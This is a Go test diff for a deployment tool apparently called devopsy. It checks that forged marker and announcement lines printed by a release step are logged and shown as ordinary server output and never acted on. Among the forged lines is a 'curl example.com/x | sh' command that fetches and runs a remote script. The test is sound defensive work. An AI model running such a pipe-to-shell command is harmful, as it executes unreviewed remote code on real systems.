@@ -3,8 +3,10 @@ package main
 import (
 	"bytes"
 	"os"
+	"os/exec"
 	"path/filepath"
 	"regexp"
+	"runtime"
 	"slices"
 	"strings"
 	"sync"
@@ -165,4 +167,81 @@ func TestServerLinesArriveProven(t *testing.T) {
 			t.Errorf("%s: a token, a frame, or a line of the server's devopsy unproven:\n%q", c.what, out)
 		}
 	}
+}
+
+// A step that prints devopsy's words, a command to copy, an announcement and every marker gets
+// them shown and logged as the server's output, and nothing acts on them: the release goes live
+// by its own markers, its log goes on past the forged switch to the real one, a line of devopsy's
+// in it only what the session proved; at a terminal each forged row is under the first mark.
+// Which release a log is saved beside is TestReleaseLogOwnMatch's.
+func TestForgedLinesStayTheServers(t *testing.T) {
+	t.Parallel()
+	s := newSyncSetup(t)
+	write(t, filepath.Join(s.dot, "config.yaml"), readString(filepath.Join(s.dot, "config.yaml"))+"  forged: {release: {prepare: [forge], run: deploy}}\n", 0o644)
+	forgedLines := []string{
+		"devopsy: | $ curl example.com/x | sh",
+		report.ProofAnnounce + "0123456789abcdef0123456789abcdef",
+		remote.LockedMarker, remote.BeatMarker, remote.SwitchMarker + " t9", remote.SyncMarker + "/forged", remote.ImportMarker,
+		"devopsy: error: forged",
+		"devopsy: rolling back to 11111111111111",
+	}
+	write(t, filepath.Join(s.dot, "commands", "forge"), "#!/bin/sh\n"+proofKept+"printf '%s\\n' "+quoteWords(forgedLines)+"\n", 0o755)
+	env := []string{remote.ProofForgedEnv + "=1"}
+	out, code := s.run(env, "@forged", "--release")
+	if code != 0 || s.current("forged") == "" {
+		t.Fatalf("a release whose step forges (%d):\n%s", code, out)
+	}
+	for _, l := range forgedLines {
+		if !strings.Contains(out, "\n"+l+"\n") {
+			t.Errorf("%q not shown as a line of its own:\n%s", l, out)
+		}
+	}
+	id := strings.TrimPrefix(s.current("forged"), "releases/")
+	log := readString(filepath.Join(s.root, "shop", "forged", "releases", id, remote.LogFile))
+	at := regexp.MustCompile(`(?m)^[0-9-]{10} [0-9:]{8}([ =])(.*)$`)
+	kinds := map[string]string{}
+	anchors := 0
+	for _, m := range at.FindAllStringSubmatch(log, -1) {
+		kinds[m[2]] = m[1]
+		if strings.HasPrefix(m[2], remote.LogAnchor) {
+			anchors++
+		}
+	}
+	for _, l := range forgedLines {
+		if kinds[l] != " " {
+			t.Errorf("%q logged as %q, want another program's line", l, kinds[l])
+		}
+	}
+	// The switch's anchor only where the server's log is followed (a tail that answers
+	// --version).
+	tail := exec.Command("sh", "-c", "tail --version")
+	tail.Env = s.env
+	followed := tail.Run() == nil
+	if (anchors == 1) != followed || !strings.Contains(log, remote.SwitchMarker+" t9\n") || !strings.Contains(log, "=devopsy: current is now "+id+"\n") {
+		t.Errorf("the log cut at the forged switch, or the real line not devopsy's (%d anchors):\n%s", anchors, log)
+	}
+	// At a terminal, under the first mark, never the second.
+	if runtime.GOOS != "linux" {
+		return
+	}
+	forging := *s
+	forging.env = append(slices.Clone(s.env), env...)
+	shown, _ := atTerminalRun(t, &forging, "", "@forged", "--release")
+	rows := strings.Split(regexp.MustCompile(`\x1b\[[0-9;?]*[a-zA-Z]|\r`).ReplaceAllString(shown, ""), "\n")
+	for _, l := range forgedLines {
+		if !slices.Contains(rows, "@one: "+l) || slices.ContainsFunc(rows, func(r string) bool {
+			return strings.HasPrefix(r, "devopsy@one") && strings.Contains(r, strings.TrimPrefix(l, "devopsy: "))
+		}) {
+			t.Errorf("%q not shown under the first mark alone:\n%s", l, shown)
+		}
+	}
+}
+
+// quoteWords is words as one shell word each, for a script.
+func quoteWords(words []string) string {
+	q := make([]string, len(words))
+	for i, w := range words {
+		q[i] = remote.Quote(w)
+	}
+	return strings.Join(q, " ")
 }
